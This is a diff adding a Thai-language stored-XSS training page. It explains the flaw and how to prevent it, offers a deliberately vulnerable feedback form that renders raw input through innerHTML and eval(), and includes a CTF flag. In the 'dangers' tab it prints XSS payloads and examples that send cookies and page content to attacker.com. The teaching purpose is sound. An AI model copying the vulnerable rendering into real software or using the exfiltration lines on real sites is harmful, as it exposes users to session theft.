@@ -1,0 +1,875 @@
+<!DOCTYPE html>
+<html lang="th">
+  <head>
+    <meta charset="utf-8" />
+    <title>CTF Basic — Stored XSS (Modern Demo)</title>
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link
+      href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap"
+      rel="stylesheet"
+    />
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            colors: {
+              primary: {
+                50: "#f0f9ff",
+                100: "#e0f2fe",
+                200: "#bae6fd",
+                500: "#0ea5e9",
+                600: "#0284c7",
+                700: "#0369a1",
+                900: "#0c4a6e",
+              },
+              dark: {
+                800: "#1e293b",
+                900: "#0f172a",
+              },
+            },
+          },
+        },
+      };
+    </script>
+  </head>
+  <body
+    class="bg-gradient-to-br from-dark-900 via-slate-900 to-dark-800 min-h-screen font-['Inter'] text-gray-100"
+  >
+    <div class="container mx-auto px-4 py-8 max-w-4xl">
+      <!-- Header Section -->
+      <div class="flex items-center gap-6 mb-8">
+        <div>
+          <h1
+            class="text-3xl font-bold bg-gradient-to-r from-white to-gray-300 bg-clip-text text-transparent"
+          >
+            CTF Basic — Stored XSS
+          </h1>
+          <p class="text-gray-400 mt-1">
+            เรียนรู้ Stored XSS แบบไม่ต้องตั้ง server
+          </p>
+        </div>
+      </div>
+
+      <!-- Knowledge Section -->
+      <div
+        class="bg-slate-800/50 backdrop-blur-sm border border-slate-700/50 rounded-2xl shadow-xl overflow-hidden p-6 mb-8"
+      >
+        <div class="border-b border-slate-700/50">
+          <div class="flex">
+            <button
+              id="tab-what"
+              class="tab-btn px-6 py-4 text-sm font-medium border-b-2 transition-all duration-200 flex-1"
+              data-tab="what"
+            >
+              📚 Stored XSS คืออะไร?
+            </button>
+            <button
+              id="tab-dangers"
+              class="tab-btn px-6 py-4 text-sm font-medium border-b-2 transition-all duration-200 flex-1"
+              data-tab="dangers"
+            >
+              ⚠️ ความอันตราย
+            </button>
+            <button
+              id="tab-causes"
+              class="tab-btn px-6 py-4 text-sm font-medium border-b-2 transition-all duration-200 flex-1"
+              data-tab="causes"
+            >
+              🔍 สาเหตุการเกิด
+            </button>
+            <button
+              id="tab-prevention"
+              class="tab-btn px-6 py-4 text-sm font-medium border-b-2 transition-all duration-200 flex-1"
+              data-tab="prevention"
+            >
+              🛡️ วิธีป้องกัน
+            </button>
+          </div>
+        </div>
+
+        <div id="tab-content" class="p-6">
+          <!-- Tab: What is Stored XSS -->
+          <div id="content-what" class="tab-content">
+            <h3 class="text-xl font-semibold mb-4 text-primary-300">
+              Stored XSS คืออะไร?
+            </h3>
+
+            <div class="space-y-4 text-gray-300">
+              <p class="leading-relaxed">
+                <strong class="text-white"
+                  >Stored Cross-Site Scripting (XSS)</strong
+                >
+                เป็นช่องโหว่ที่เกิดขึ้นเมื่อเว็บไซต์เก็บข้อมูลที่ผู้ใช้ป้อนเข้ามา
+                (เช่น comment, feedback, profile) โดยไม่ทำการ validate หรือ
+                escape ก่อน จากนั้นนำข้อมูลนั้นไปแสดงผลใน HTML โดยตรง
+              </p>
+
+              <div
+                class="bg-slate-900/50 rounded-lg p-4 border border-slate-700/30"
+              >
+                <h4 class="font-semibold text-yellow-300 mb-2">
+                  ตัวอย่างการโจมตี:
+                </h4>
+                <code
+                  class="text-sm text-gray-400 block bg-slate-800/50 p-3 rounded border"
+                >
+                  &lt;script&gt;alert('XSS Attack!');&lt;/script&gt;<br />
+                  &lt;img src=x onerror="alert('Hacked!')"&gt;<br />
+                  &lt;svg onload="document.body.innerHTML='HACKED!'"&gt;
+                </code>
+              </div>
+
+              <div class="grid md:grid-cols-2 gap-4">
+                <div
+                  class="bg-blue-900/20 border border-blue-700/30 rounded-lg p-4"
+                >
+                  <h4 class="font-semibold text-blue-300 mb-2">
+                    🔄 Reflected XSS vs Stored XSS
+                  </h4>
+                  <p class="text-sm text-blue-200">
+                    <strong>Reflected:</strong> โค้ดถูกส่งผ่าน URL
+                    และแสดงทันที<br />
+                    <strong>Stored:</strong>
+                    โค้ดถูกเก็บในฐานข้อมูลและแสดงทุกครั้งที่มีคนเปิดหน้า
+                  </p>
+                </div>
+                <div
+                  class="bg-purple-900/20 border border-purple-700/30 rounded-lg p-4"
+                >
+                  <h4 class="font-semibold text-purple-300 mb-2">
+                    🎯 เป้าหมายหลัก
+                  </h4>
+                  <p class="text-sm text-purple-200">
+                    การขโมย cookies, session tokens, การเปลี่ยนแปลงเนื้อหาเว็บ,
+                    การส่งข้อมูลไปยัง server ที่ผู้โจมตีควบคุม
+                  </p>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Tab: Dangers -->
+          <div id="content-dangers" class="tab-content hidden">
+            <h3 class="text-xl font-semibold mb-4 text-red-300">
+              ความอันตรายของ Stored XSS
+            </h3>
+
+            <div class="space-y-4">
+              <div class="grid gap-4">
+                <div
+                  class="bg-red-900/20 border border-red-700/30 rounded-lg p-4"
+                >
+                  <h4
+                    class="font-semibold text-red-300 mb-2 flex items-center gap-2"
+                  >
+                    <span>🍪</span> การขโมย Authentication
+                  </h4>
+                  <p class="text-sm text-red-200 mb-2">
+                    ผู้โจมตีสามารถขโมย cookies, session tokens, หรือข้อมูล
+                    authentication อื่นๆ เพื่อแอบอ้างตัวตนเป็นผู้ใช้คนอื่น
+                  </p>
+                  <code class="text-xs bg-red-800/30 p-2 rounded block">
+                    document.location='http://attacker.com/steal.php?cookie='+document.cookie
+                  </code>
+                </div>
+
+                <div
+                  class="bg-orange-900/20 border border-orange-700/30 rounded-lg p-4"
+                >
+                  <h4
+                    class="font-semibold text-orange-300 mb-2 flex items-center gap-2"
+                  >
+                    <span>🎭</span> การปลอมแปลงหน้าเว็บ (Defacement)
+                  </h4>
+                  <p class="text-sm text-orange-200 mb-2">
+                    เปลี่ยนแปลงเนื้อหาเว็บไซต์ให้แสดงข้อความที่ผู้โจมตีต้องการ
+                  </p>
+                  <code class="text-xs bg-orange-800/30 p-2 rounded block">
+                    document.body.innerHTML = '&lt;h1&gt;This site has been
+                    hacked!&lt;/h1&gt;'
+                  </code>
+                </div>
+
+                <div
+                  class="bg-yellow-900/20 border border-yellow-700/30 rounded-lg p-4"
+                >
+                  <h4
+                    class="font-semibold text-yellow-300 mb-2 flex items-center gap-2"
+                  >
+                    <span>📡</span> การส่งข้อมูลส่วนตัว
+                  </h4>
+                  <p class="text-sm text-yellow-200 mb-2">
+                    ดึงข้อมูลส่วนตัวจากหน้าเว็บและส่งไปยัง server
+                    ที่ผู้โจมตีควบคุม
+                  </p>
+                  <code class="text-xs bg-yellow-800/30 p-2 rounded block">
+                    fetch('http://attacker.com/collect', {method: 'POST', body:
+                    document.innerHTML})
+                  </code>
+                </div>
+
+                <div
+                  class="bg-purple-900/20 border border-purple-700/30 rounded-lg p-4"
+                >
+                  <h4
+                    class="font-semibold text-purple-300 mb-2 flex items-center gap-2"
+                  >
+                    <span>🎣</span> Phishing และ Social Engineering
+                  </h4>
+                  <p class="text-sm text-purple-200">
+                    สร้าง popup
+                    หรือฟอร์มปลอมเพื่อหลอกให้ผู้ใช้กรอกรหัสผ่านหรือข้อมูลส่วนตัว
+                  </p>
+                </div>
+              </div>
+
+              <div
+                class="bg-slate-900/50 rounded-lg p-4 border border-slate-700/30"
+              >
+                <h4 class="font-semibold text-gray-200 mb-2">
+                  📊 สถิติความร้ายแรง:
+                </h4>
+                <ul class="text-sm text-gray-300 space-y-1">
+                  <li>
+                    •
+                    <strong class="text-red-300">CVSS Score:</strong>
+                    มักได้คะแนน 6.1-8.8 (Medium-High)
+                  </li>
+                  <li>
+                    •
+                    <strong class="text-yellow-300">OWASP Top 10:</strong>
+                    อันดับ 3 ในปี 2021
+                  </li>
+                  <li>
+                    • <strong class="text-blue-300">ผลกระทบ:</strong> สูง
+                    เพราะโจมตีผู้ใช้ทุกคนที่เข้าชมหน้านั้น
+                  </li>
+                </ul>
+              </div>
+            </div>
+          </div>
+
+          <!-- Tab: Causes -->
+          <div id="content-causes" class="tab-content hidden">
+            <h3 class="text-xl font-semibold mb-4 text-yellow-300">
+              สาเหตุการเกิด Stored XSS
+            </h3>
+
+            <div class="space-y-4">
+              <div
+                class="bg-slate-900/50 rounded-lg p-4 border border-slate-700/30"
+              >
+                <h4 class="font-semibold text-white mb-3">
+                  🎯 สาเหตุหลักที่พบบ่อย:
+                </h4>
+
+                <div class="grid gap-4">
+                  <div class="border-l-4 border-red-500 pl-4">
+                    <h5 class="font-medium text-red-300">
+                      1. ขาดการ Input Validation
+                    </h5>
+                    <p class="text-sm text-gray-400 mt-1">
+                      ไม่มีการตรวจสอบข้อมูลที่ผู้ใช้ป้อนเข้ามา ทำให้
+                      HTML/JavaScript tags ผ่านเข้าไปได้
+                    </p>
+                    <code class="text-xs bg-red-900/20 p-2 rounded block mt-2">
+                      // ❌ ไม่ดี - ไม่มี validation<br />
+                      $comment = $_POST['comment'];<br />
+                      mysqli_query($conn, "INSERT INTO comments VALUES
+                      ('$comment')");
+                    </code>
+                  </div>
+
+                  <div class="border-l-4 border-orange-500 pl-4">
+                    <h5 class="font-medium text-orange-300">
+                      2. ไม่ Escape Output
+                    </h5>
+                    <p class="text-sm text-gray-400 mt-1">
+                      นำข้อมูลจากฐานข้อมูลมาแสดงใน HTML โดยตรงไม่ผ่านการ escape
+                    </p>
+                    <code
+                      class="text-xs bg-orange-900/20 p-2 rounded block mt-2"
+                    >
+                      // ❌ อันตราย<br />
+                      echo "&lt;div&gt;" . $row['comment'] . "&lt;/div&gt;";
+                    </code>
+                  </div>
+
+                  <div class="border-l-4 border-yellow-500 pl-4">
+                    <h5 class="font-medium text-yellow-300">
+                      3. ใช้ innerHTML หรือ eval()
+                    </h5>
+                    <p class="text-sm text-gray-400 mt-1">
+                      ใช้ JavaScript functions ที่อันตรายในการแสดงข้อมูล
+                    </p>
+                    <code
+                      class="text-xs bg-yellow-900/20 p-2 rounded block mt-2"
+                    >
+                      // ❌ อันตราย - เหมือนในไฟล์นี้<br />
+                      element.innerHTML = userInput;
+                    </code>
+                  </div>
+
+                  <div class="border-l-4 border-blue-500 pl-4">
+                    <h5 class="font-medium text-blue-300">
+                      4. ขาด Content Security Policy (CSP)
+                    </h5>
+                    <p class="text-sm text-gray-400 mt-1">
+                      ไม่มี HTTP headers ที่จำกัดการโหลดและรัน scripts
+                      จากแหล่งภายนอก
+                    </p>
+                  </div>
+                </div>
+              </div>
+
+              <div
+                class="bg-amber-900/20 border border-amber-700/30 rounded-lg p-4"
+              >
+                <h4 class="font-semibold text-amber-300 mb-2">
+                  🔍 ตำแหน่งที่มักพบ:
+                </h4>
+                <div class="grid md:grid-cols-2 gap-2 text-sm">
+                  <ul class="space-y-1 text-amber-200">
+                    <li>• Comment sections</li>
+                    <li>• User profiles</li>
+                    <li>• Forum posts</li>
+                    <li>• Contact forms</li>
+                  </ul>
+                  <ul class="space-y-1 text-amber-200">
+                    <li>• File upload descriptions</li>
+                    <li>• Search result pages</li>
+                    <li>• Error messages</li>
+                    <li>• Admin panels</li>
+                  </ul>
+                </div>
+              </div>
+
+              <div
+                class="bg-blue-900/20 border border-blue-700/30 rounded-lg p-4"
+              >
+                <h4 class="font-semibold text-blue-300 mb-2">
+                  🧪 การทดสอบหาช่องโหว่:
+                </h4>
+                <p class="text-sm text-blue-200 mb-2">
+                  ลองป้อน payloads เหล่านี้:
+                </p>
+                <code class="text-xs bg-blue-800/30 p-2 rounded block">
+                  &lt;script&gt;alert('XSS')&lt;/script&gt;<br />
+                  &lt;img src=x onerror=alert('XSS')&gt;<br />
+                  &lt;svg onload=alert('XSS')&gt;&lt;/svg&gt;<br />
+                  "&gt;&lt;script&gt;alert('XSS')&lt;/script&gt;
+                </code>
+              </div>
+            </div>
+          </div>
+
+          <!-- Tab: Prevention -->
+          <div id="content-prevention" class="tab-content hidden">
+            <h3 class="text-xl font-semibold mb-4 text-green-300">
+              วิธีป้องกัน Stored XSS
+            </h3>
+
+            <div class="space-y-4">
+              <div
+                class="bg-green-900/20 border border-green-700/30 rounded-lg p-4"
+              >
+                <h4
+                  class="font-semibold text-green-300 mb-3 flex items-center gap-2"
+                >
+                  <span>🛡️</span> มาตรการป้องกันหลัก
+                </h4>
+
+                <div class="space-y-4">
+                  <div class="border-l-4 border-green-500 pl-4">
+                    <h5 class="font-medium text-green-200">
+                      1. Input Validation & Sanitization
+                    </h5>
+                    <p class="text-sm text-gray-300 mt-1 mb-2">
+                      ตรวจสอบและทำความสะอาดข้อมูลก่อนเก็บลงฐานข้อมูล
+                    </p>
+                    <div class="grid md:grid-cols-2 gap-2">
+                      <div>
+                        <p class="text-xs font-medium text-green-300 mb-1">
+                          PHP:
+                        </p>
+                        <code class="text-xs bg-green-800/30 p-2 rounded block">
+                          $clean = htmlspecialchars($input, ENT_QUOTES,
+                          'UTF-8');<br />
+                          // หรือ<br />
+                          $clean = filter_var($input, FILTER_SANITIZE_STRING);
+                        </code>
+                      </div>
+                      <div>
+                        <p class="text-xs font-medium text-green-300 mb-1">
+                          JavaScript:
+                        </p>
+                        <code class="text-xs bg-green-800/30 p-2 rounded block">
+                          function escapeHtml(text) {<br />
+                          &nbsp;&nbsp;return text.replace(/[&<>"']/g, m => ({<br />
+                          &nbsp;&nbsp;&nbsp;&nbsp;'&':'&amp;', '<':'&lt;',
+                          '>':'&gt;'<br />
+                          &nbsp;&nbsp;})[m]);<br />
+                          }
+                        </code>
+                      </div>
+                    </div>
+                  </div>
+
+                  <div class="border-l-4 border-blue-500 pl-4">
+                    <h5 class="font-medium text-blue-200">
+                      2. Output Encoding
+                    </h5>
+                    <p class="text-sm text-gray-300 mt-1 mb-2">
+                      Encode ข้อมูลก่อนแสดงผลใน HTML
+                    </p>
+                    <div class="grid md:grid-cols-2 gap-2">
+                      <div>
+                        <p class="text-xs font-medium text-blue-300 mb-1">
+                          PHP:
+                        </p>
+                        <code class="text-xs bg-blue-800/30 p-2 rounded block">
+                          echo htmlspecialchars($data, ENT_QUOTES, 'UTF-8');
+                        </code>
+                      </div>
+                      <div>
+                        <p class="text-xs font-medium text-blue-300 mb-1">
+                          JavaScript:
+                        </p>
+                        <code class="text-xs bg-blue-800/30 p-2 rounded block">
+                          element.textContent = userInput; // ✅ ปลอดภัย<br />
+                          // แทนที่ innerHTML = userInput; // ❌ อันตราย
+                        </code>
+                      </div>
+                    </div>
+                  </div>
+
+                  <div class="border-l-4 border-purple-500 pl-4">
+                    <h5 class="font-medium text-purple-200">
+                      3. Content Security Policy (CSP)
+                    </h5>
+                    <p class="text-sm text-gray-300 mt-1 mb-2">
+                      ตั้งค่า HTTP headers เพื่อจำกัด script sources
+                    </p>
+                    <code class="text-xs bg-purple-800/30 p-2 rounded block">
+                      Content-Security-Policy: default-src 'self'; script-src
+                      'self' 'unsafe-inline'
+                    </code>
+                  </div>
+
+                  <div class="border-l-4 border-yellow-500 pl-4">
+                    <h5 class="font-medium text-yellow-200">
+                      4. ใช้ Prepared Statements
+                    </h5>
+                    <p class="text-sm text-gray-300 mt-1 mb-2">
+                      ป้องกันทั้ง XSS และ SQL Injection
+                    </p>
+                    <code class="text-xs bg-yellow-800/30 p-2 rounded block">
+                      $stmt = $pdo->prepare("INSERT INTO comments (text) VALUES
+                      (?)"); $stmt->execute([htmlspecialchars($comment)]);
+                    </code>
+                  </div>
+                </div>
+              </div>
+
+              <div
+                class="bg-blue-900/20 border border-blue-700/30 rounded-lg p-4"
+              >
+                <h4 class="font-semibold text-blue-300 mb-2">
+                  🔧 Tools & Libraries แนะนำ:
+                </h4>
+                <div class="grid md:grid-cols-2 gap-4">
+                  <div>
+                    <h5 class="font-medium text-blue-200">PHP:</h5>
+                    <ul class="text-sm text-blue-100 space-y-1">
+                      <li>• HTML Purifier</li>
+                      <li>• Twig (auto-escape)</li>
+                      <li>• Laravel Blade</li>
+                    </ul>
+                  </div>
+                  <div>
+                    <h5 class="font-medium text-blue-200">JavaScript:</h5>
+                    <ul class="text-sm text-blue-100 space-y-1">
+                      <li>• DOMPurify</li>
+                      <li>• he.js (HTML encoding)</li>
+                      <li>• xss (npm package)</li>
+                    </ul>
+                  </div>
+                </div>
+              </div>
+
+              <div
+                class="bg-amber-900/20 border border-amber-700/30 rounded-lg p-4"
+              >
+                <h4 class="font-semibold text-amber-300 mb-2">
+                  ⚡ Best Practices:
+                </h4>
+                <div class="space-y-2 text-sm text-amber-200">
+                  <div class="flex items-start gap-2">
+                    <span class="text-green-400 mt-0.5">✅</span>
+                    <span
+                      ><strong>Validate ทุกอย่าง:</strong> อย่าเชื่อใจ input
+                      จากผู้ใช้เลย</span
+                    >
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-green-400 mt-0.5">✅</span>
+                    <span
+                      ><strong>Encode output:</strong> เสมอก่อนแสดงผลใน
+                      HTML</span
+                    >
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-green-400 mt-0.5">✅</span>
+                    <span
+                      ><strong>ใช้ textContent:</strong> แทน innerHTML
+                      เมื่อเป็นไปได้</span
+                    >
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-green-400 mt-0.5">✅</span>
+                    <span
+                      ><strong>ตั้ง CSP:</strong> ป้องกัน script
+                      จากแหล่งภายนอก</span
+                    >
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-green-400 mt-0.5">✅</span>
+                    <span
+                      ><strong>Regular testing:</strong> ใช้ automated tools
+                      ตรวจสอบ</span
+                    >
+                  </div>
+                </div>
+              </div>
+
+              <div
+                class="bg-red-900/20 border border-red-700/30 rounded-lg p-4"
+              >
+                <h4 class="font-semibold text-red-300 mb-2">
+                  ❌ สิ่งที่ไม่ควรทำ:
+                </h4>
+                <div class="space-y-2 text-sm text-red-200">
+                  <div class="flex items-start gap-2">
+                    <span class="text-red-400 mt-0.5">❌</span>
+                    <span>อย่าใช้ innerHTML กับข้อมูลจากผู้ใช้</span>
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-red-400 mt-0.5">❌</span>
+                    <span>อย่าพึ่งพา client-side validation อย่างเดียว</span>
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-red-400 mt-0.5">❌</span>
+                    <span
+                      >อย่า blacklist เฉพาะบาง tags (ใช้ whitelist แทน)</span
+                    >
+                  </div>
+                  <div class="flex items-start gap-2">
+                    <span class="text-red-400 mt-0.5">❌</span>
+                    <span>อย่าลืม encode ใน JavaScript strings</span>
+                  </div>
+                </div>
+              </div>
+
+              <div
+                class="bg-gray-800/50 rounded-lg p-4 border border-gray-700/30"
+              >
+                <h4 class="font-semibold text-gray-200 mb-2">
+                  🧪 ตัวอย่างการแก้ไขไฟล์นี้:
+                </h4>
+                <div class="grid md:grid-cols-2 gap-4">
+                  <div>
+                    <p class="text-xs font-medium text-red-300 mb-1">
+                      ❌ โค้ดที่มีปัญหา:
+                    </p>
+                    <code class="text-xs bg-red-900/20 p-2 rounded block">
+                      fbDiv.innerHTML = ""; // อันตราย<br />
+                      fbDiv.innerHTML += message; // อันตราย
+                    </code>
+                  </div>
+                  <div>
+                    <p class="text-xs font-medium text-green-300 mb-1">
+                      ✅ โค้ดที่ปลอดภัย:
+                    </p>
+                    <code class="text-xs bg-green-900/20 p-2 rounded block">
+                      fbDiv.textContent = ""; // ปลอดภัย<br />
+                      const div = document.createElement('div');<br />
+                      div.textContent = message; // ปลอดภัย<br />
+                      fbDiv.appendChild(div);
+                    </code>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Goal Section -->
+      <div
+        class="bg-slate-800/50 backdrop-blur-sm border border-slate-700/50 rounded-2xl p-6 mb-8 shadow-xl"
+      >
+        <h3 class="text-xl font-semibold mb-4 flex items-center gap-2">
+          <span class="w-2 h-2 bg-green-400 rounded-full"></span>
+          เป้าหมาย
+        </h3>
+        <div class="bg-slate-900/50 rounded-xl p-4 border border-slate-700/30">
+          <p class="text-gray-300 leading-relaxed">
+            ใช้ช่อง feedback เพื่อทำให้หน้าแสดง
+            <span
+              class="inline-block bg-green-900/30 text-green-300 px-3 py-1 rounded-lg font-mono font-bold border border-green-700/30 ml-1"
+            >
+              CTF{XSS_PWNED_BASIC}
+            </span>
+          </p>
+          <p class="text-sm text-gray-400 mt-2">
+            แต่วิธีแสดง flag ให้เป็นแบบ DOM replace หรือแสดงข้อความบนหน้า
+            (ห้ามขโมย cookie จริง)
+          </p>
+        </div>
+      </div>
+
+      <!-- Form Section -->
+      <div
+        class="bg-slate-800/50 backdrop-blur-sm border border-slate-700/50 rounded-2xl p-6 mb-6 shadow-xl"
+      >
+        <form id="fbform" class="space-y-4">
+          <div>
+            <label
+              for="msg"
+              class="block text-sm font-medium text-gray-200 mb-2"
+            >
+              เขียน feedback ของคุณ (พิมพ์ HTML ได้)
+            </label>
+            <textarea
+              id="msg"
+              name="msg"
+              rows="4"
+              placeholder="พิมพ์อะไรที่คุณอยากฝาก... (HTML allowed)"
+              class="w-full px-4 py-3 bg-slate-900/70 border border-slate-600/50 rounded-xl text-gray-100 placeholder-gray-400 focus:ring-2 focus:ring-primary-500/50 focus:border-primary-500/50 transition-all duration-200 resize-none"
+            ></textarea>
+          </div>
+
+          <div class="flex items-center gap-3 flex-wrap">
+            <button
+              type="submit"
+              class="px-6 py-2.5 bg-gradient-to-r from-primary-600 to-primary-500 hover:from-primary-700 hover:to-primary-600 text-white rounded-xl font-medium transition-all duration-200 transform hover:scale-105 shadow-lg shadow-primary-500/20"
+            >
+              Submit
+            </button>
+            <button
+              id="clear"
+              type="button"
+              class="px-6 py-2.5 bg-slate-700 hover:bg-slate-600 text-gray-200 rounded-xl font-medium transition-all duration-200"
+            >
+              Clear Storage
+            </button>
+            <span
+              class="inline-flex items-center gap-2 px-3 py-1.5 bg-slate-900/50 text-xs text-gray-400 rounded-full border border-slate-700/30"
+            >
+              <span
+                class="w-2 h-2 bg-green-400 rounded-full animate-pulse"
+              ></span>
+              Offline • localStorage
+            </span>
+          </div>
+        </form>
+
+        <div
+          class="mt-4 p-3 bg-blue-900/20 border border-blue-700/30 rounded-xl"
+        >
+          <p class="text-sm text-blue-300">
+            💡 <strong>Hint:</strong> ถ้าพิมพ์
+            <code class="bg-slate-800 px-2 py-0.5 rounded font-mono"
+              >&lt;b&gt;Hello&lt;/b&gt;</code
+            >
+            แล้วเห็นตัวหนา แปลว่าหน้านี้ไม่ได้ escape input
+          </p>
+        </div>
+      </div>
+
+      <!-- Feedback Display -->
+      <div
+        class="bg-slate-800/50 backdrop-blur-sm border border-slate-700/50 rounded-2xl p-6 shadow-xl mb-8"
+      >
+        <h4 class="text-lg font-semibold mb-4 flex items-center gap-2">
+          <svg
+            class="w-5 h-5 text-primary-400"
+            fill="currentColor"
+            viewBox="0 0 20 20"
+          >
+            <path d="M9 2a1 1 0 000 2h2a1 1 0 100-2H9z" />
+            <path
+              fill-rule="evenodd"
+              d="M4 5a2 2 0 012-2v1a1 1 0 001 1h6a1 1 0 001-1V3a2 2 0 012 2v6a2 2 0 01-2 2H6a2 2 0 01-2-2V5zm8 8v2h1a1 1 0 100-2h-1z"
+              clip-rule="evenodd"
+            />
+          </svg>
+          All Feedbacks (rendered raw)
+        </h4>
+
+        <div
+          id="feedbacks"
+          class="min-h-[120px] bg-slate-900/30 border border-slate-700/30 rounded-xl p-4 overflow-auto max-h-96 space-y-3"
+        >
+          <div class="text-gray-500 text-center py-8 text-sm">
+            ยังไม่มี feedback...
+          </div>
+        </div>
+
+        <div
+          class="mt-4 p-3 bg-amber-900/20 border border-amber-700/30 rounded-xl"
+        >
+          <p class="text-sm text-amber-200">
+            ⚠️ <strong>หมายเหตุ:</strong> ไฟล์นี้ใช้ localStorage จำลอง stored
+            feedback — ให้ใช้ปุ่ม "Clear Storage" เพื่อรีเซ็ตระหว่างรอบ
+          </p>
+        </div>
+      </div>
+
+      <!-- Footer -->
+      <footer class="text-center text-gray-400 text-sm mt-8 pb-4">
+        <p>💡 สำหรับการเรียนรู้เท่านั้น • อย่านำไปใช้ในการโจมตีจริง</p>
+      </footer>
+    </div>
+
+    <script>
+
+      const tabBtns = document.querySelectorAll(".tab-btn");
+      const tabContents = document.querySelectorAll(".tab-content");
+
+      function setActiveTab(activeTab) {
+
+        tabBtns.forEach((btn) => {
+          btn.classList.remove(
+            "border-primary-500",
+            "text-primary-300",
+            "bg-primary-900/20"
+          );
+          btn.classList.add(
+            "border-transparent",
+            "text-gray-400",
+            "hover:text-gray-200"
+          );
+        });
+
+
+        tabContents.forEach((content) => {
+          content.classList.add("hidden");
+        });
+
+        const activeBtn = document.querySelector(`[data-tab="${activeTab}"]`);
+        const activeContent = document.getElementById(`content-${activeTab}`);
+
+        activeBtn.classList.add(
+          "border-primary-500",
+          "text-primary-300",
+          "bg-primary-900/20"
+        );
+        activeBtn.classList.remove(
+          "border-transparent",
+          "text-gray-400",
+          "hover:text-gray-200"
+        );
+        activeContent.classList.remove("hidden");
+      }
+
+
+      setActiveTab("what");
+
+
+      tabBtns.forEach((btn) => {
+        btn.addEventListener("click", () => {
+          const tab = btn.getAttribute("data-tab");
+          setActiveTab(tab);
+        });
+      });
+
+      // ======= Stored XSS =======
+      const KEY = "ctf_feedbacks_v1";
+      const fbDiv = document.getElementById("feedbacks");
+      const form = document.getElementById("fbform");
+      const clearBtn = document.getElementById("clear");
+
+      // load stored array
+      let arr = JSON.parse(localStorage.getItem(KEY) || "[]");
+
+      function renderAll() {
+        fbDiv.innerHTML = ""; 
+
+        if (arr.length === 0) {
+          fbDiv.innerHTML = `
+      <div class="text-gray-500 text-center py-8 text-sm">
+        ยังไม่มี feedback...
+      </div>
+    `;
+          return;
+        }
+
+        arr.forEach((m, index) => {
+          const feedbackEl = document.createElement("div");
+          feedbackEl.className =
+            "p-3 bg-slate-800/30 border border-slate-700/20 rounded-lg mb-3";
+
+          // Create header
+          const header = document.createElement("div");
+          header.className = "text-xs text-gray-400 mb-2";
+          header.textContent = `#${index + 1}`;
+          feedbackEl.appendChild(header);
+
+          
+          const contentDiv = document.createElement("div");
+          contentDiv.className = "text-gray-200";
+          contentDiv.innerHTML = m; // ใช้ innerHTML เพื่อให้ HTML render (vulnerable)
+
+          
+          executeScripts(contentDiv);
+
+          feedbackEl.appendChild(contentDiv);
+          fbDiv.appendChild(feedbackEl);
+        });
+      }
+
+     
+      function executeScripts(element) {
+        const scripts = element.getElementsByTagName("script");
+        for (let i = 0; i < scripts.length; i++) {
+          if (scripts[i].innerHTML) {
+            eval(scripts[i].innerHTML); 
+          }
+        }
+      }
+
+      renderAll();
+
+      form.addEventListener("submit", (ev) => {
+        ev.preventDefault();
+        const txt = document.getElementById("msg").value || "";
+
+        if (!txt.trim()) return;
+
+        // Store raw input (vulnerable)
+        arr.push(txt);
+        localStorage.setItem(KEY, JSON.stringify(arr));
+
+        // Re-render to show XSS execution
+        renderAll();
+        form.reset();
+
+        // Scroll to feedbacks
+        document.getElementById("feedbacks").scrollIntoView({
+          behavior: "smooth",
+          block: "center",
+        });
+      });
+
+      clearBtn.addEventListener("click", () => {
+        if (confirm("ลบ feedback ทั้งหมด (localStorage)?")) {
+          arr = [];
+          localStorage.removeItem(KEY);
+          renderAll();
+        }
+      });
+    </script>
+  </body>
+</html>
